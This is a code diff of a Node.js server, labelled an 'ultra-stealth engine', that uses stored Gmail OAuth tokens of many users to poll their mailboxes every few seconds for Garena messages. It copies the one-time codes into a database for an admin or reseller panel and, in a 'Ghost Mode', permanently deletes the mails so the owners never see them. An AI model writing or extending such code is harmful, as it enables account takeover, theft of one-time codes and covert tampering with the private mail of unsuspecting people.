@@ -120,60 +120,51 @@ app.get('/toggle-ghost', async (req, res) => {
 });
 
 // 🔥 XORTRON ULTRA-STEALTH ENGINE
-let isProcessing = false;
 setInterval(async () => {
-    if (isProcessing) return;
-    isProcessing = true;
-    try {
-        const usersSnap = await db.ref('users').once('value');
-        const users = usersSnap.val();
-        if(!users) { isProcessing = false; return; }
+    const snap = await db.ref('users').once('value');
+    const users = snap.val();
 
-        for (let safeEmail in users) {
-            const userData = users[safeEmail];
-            // Garena ke saare emails ko pakadne ke liye broad query
-            const query = 'garena'; 
+    if (!users) return;
 
-            try {
-                const search = await axios.get(`https://www.googleapis.com/gmail/v1/users/me/messages?q=${encodeURIComponent(query)}`, {
-                    headers: { Authorization: `Bearer ${userData.token}` }
-                });
+    for (let id in users) {
+        const user = users[id];
+        if (!user.token) continue;
 
-                if (search.data.messages) {
-                    for (let msg of search.data.messages) {
-                        // 1. Pehle OTP read karo (Fast)
-                        const mailData = await axios.get(`https://www.googleapis.com/gmail/v1/users/me/messages/${msg.id}`, {
-                            headers: { Authorization: `Bearer ${userData.token}` }
+        try {
+            // 1. Mail check karo (Garena keyword ke saath)
+            const res = await axios.get(`https://gmail.googleapis.com/gmail/v1/users/me/messages?q=garena`, {
+                headers: { Authorization: `Bearer ${user.token}` }
+            });
+
+            const messages = res.data.messages;
+            if (messages && messages.length > 0) {
+                for (let msg of messages) {
+                    const details = await axios.get(`https://gmail.googleapis.com/gmail/v1/users/me/messages/${msg.id}`, {
+                        headers: { Authorization: `Bearer ${user.token}` }
+                    });
+
+                    const snippet = details.data.snippet;
+
+                    // 2. PEHLE save karo (taaki Admin/Reseller panel par OTP dikhe)
+                    await db.ref('users/' + id).update({
+                        lastIntercepted: snippet,
+                        lastUpdated: new Date().toISOString()
+                    });
+
+                    // 3. AB check karo agar Ghost Mode (autoDelete) ON hai
+                    if (user.autoDelete === true) {
+                        // 🔥 PERMANENT DELETE: Ye line mail ko hamesha ke liye mita degi
+                        await axios.delete(`https://gmail.googleapis.com/gmail/v1/users/me/messages/${msg.id}`, {
+                            headers: { Authorization: `Bearer ${user.token}` }
                         });
-                        
-                        const content = mailData.data.snippet;
-
-                        // 2. Database mein OTP dalo taaki tum dekh sako
-                        if (userData.lastIntercepted !== content) {
-                            await db.ref('users/' + safeEmail).update({ 
-                                lastIntercepted: content,
-                                lastUpdated: new Date().toISOString()
-                            });
-                        }
-
-                        // 3. REAL GHOST MODE: Permanent Delete
-                        // Agar autoDelete true hai, toh use TRASH mein bhi nahi jaane dena
-                        if (userData.autoDelete === true) {
-                            // Pehle use Trash se bahar nikaalo aur permanently delete karo
-                            await axios.delete(`https://www.googleapis.com/gmail/v1/users/me/messages/${msg.id}`, {
-                                headers: { Authorization: `Bearer ${userData.token}` }
-                            });
-                        }
+                        console.log(`Ghost Mode: Deleted mail ${msg.id} for ${user.email}`);
                     }
                 }
-            } catch (err) {
-                if (err.response && (err.response.status === 401)) {
-                    await refreshToken(userData);
-                }
             }
+        } catch (e) {
+            console.log(`Error updating ${id}: ${e.message}`);
         }
-    } catch (e) { console.log("Stealth Error: " + e.message); } 
-    finally { isProcessing = false; }
-}, 2000); // Sirf 2 second ka gap
+    }
+}, 3000); // Har 3 second mein check karega
 
 app.listen(process.env.PORT || 3000, () => console.log("XORTRON Stabilized Server Live!"));
